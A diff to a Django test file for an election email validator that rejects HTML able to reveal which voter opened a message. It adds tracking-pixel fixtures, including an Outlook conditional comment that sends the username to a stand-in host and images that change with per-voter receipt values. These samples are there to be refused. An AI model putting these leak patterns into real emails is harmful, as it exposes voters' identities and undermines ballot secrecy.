@@ -24,6 +24,9 @@ TRACKING_HTML = (
     '<meta http-equiv="REFRESH" content="0">',
     '<meta name="x" content="https://evil.example/pixel">',
     '<img src="https://x/static-tracker.png">',
+    # Outlook reads a conditional comment, so what is inside it loads for the voter.
+    '<!--[if mso]><img src="https://t.example/?u={{ username }}"><![endif]-->',
+    "<!-- {% firstof username %} -->",
     "{% if username|length > 3 %}<img src=\"https://x/p.png\">{% endif %}",
 )
 
@@ -39,7 +42,6 @@ BRANCHING_HTML = (
     '{% if not email %}<img src="https://evil.example/t.png">{% endif %}',
     '{% firstof username "x" %}',
     '{% with u=username %}{% if u|length != 24 %}<img src="https://evil.example/t.png">{% endif %}{% endwith %}',
-    "{% for c in username %}{{ c }}{% endfor %}",
     "{{ username|slice:':3' }}",
     "{{ username|first }}",
     "{{ credential_public_id|length }}",
@@ -47,9 +49,15 @@ BRANCHING_HTML = (
     "{% ifchanged username %}a{% endifchanged %}",
     "{% regroup username by x as y %}",
     "{% now 'Y' as year %}{{ email|default:year }}",
+    # The receipt's own values differ per voter too.
+    '{% if chain_hash|slice:":1" == "a" %}<img src="https://t.example/a">{% endif %}',
+    '{% if weight == "1" %}<img src="https://t.example/a">{% endif %}',
+    "{% if previous_chain_hash %}a{% endif %}",
 )
 
 ACCEPTABLE_HTML = (
+    "<p>{{ nonce }} {{ weight }} {{ chain_hash }} {{ previous_chain_hash }}</p>",
+    "<!-- plain comment --><!--[if mso]><p>Outlook</p><![endif]-->{# not an HTML comment: {{ username }} #}",
     "{% if username %}Hello {{ username }}{% else %}Hello{% endif %}",
     "{% if not username or election_name %}a{% endif %}",
     "{% if election_name %}<p>{{ election_name }}</p>{% endif %}<p>{{ full_name|escape }}</p>",
@@ -72,6 +80,14 @@ class ElectionEmailTrackingCheckTests(TestCase):
         for html in BRANCHING_HTML:
             with self.subTest(html=html), self.assertRaisesRegex(ValueError, "could report"):
                 validate_election_email_html(html)
+
+    def test_html_that_loops_over_a_voter_value_is_refused(self) -> None:
+        # Looping over text is refused by the template engine itself, before the voter check reads the source.
+        for variable in ("username", "nonce"):
+            with self.subTest(variable=variable), self.assertRaises(ValueError):
+                validate_election_email_html(
+                    f'{{% for c in {variable} %}}{{% if c == "0" %}}<img src="https://t.example/a">{{% endif %}}{{% endfor %}}'
+                )
 
     def test_html_that_only_shows_voter_values_as_text_or_links_to_the_vote_page_is_accepted(self) -> None:
         for html in ACCEPTABLE_HTML:
@@ -104,6 +120,18 @@ class ElectionEmailTrackingCheckTests(TestCase):
 
         with self.assertRaisesRegex(ValueError, "could report"):
             validate_election_email_html(f'{{% extends "{EMAIL_LAYOUT_TEMPLATE_NAME}" %}}{{% block content %}}hi{{% endblock %}}')
+
+    def test_a_comment_in_a_styled_layout_is_checked_after_css_inlining(self) -> None:
+        EmailTemplate.objects.update_or_create(
+            name=EMAIL_LAYOUT_TEMPLATE_NAME,
+            defaults={
+                "html_content": "<style>p { color: red }</style><!--[if mso]><b>{{ username }}</b><![endif]-->"
+                "{% block content %}{% endblock %}"
+            },
+        )
+
+        with self.assertRaisesRegex(ValueError, "could report"):
+            validate_election_email_html(f'{{% extends "{EMAIL_LAYOUT_TEMPLATE_NAME}" %}}{{% block content %}}<p>hi</p>{{% endblock %}}')
 
     def test_the_layout_an_email_extends_is_checked_too(self) -> None:
         EmailTemplate.objects.update_or_create(
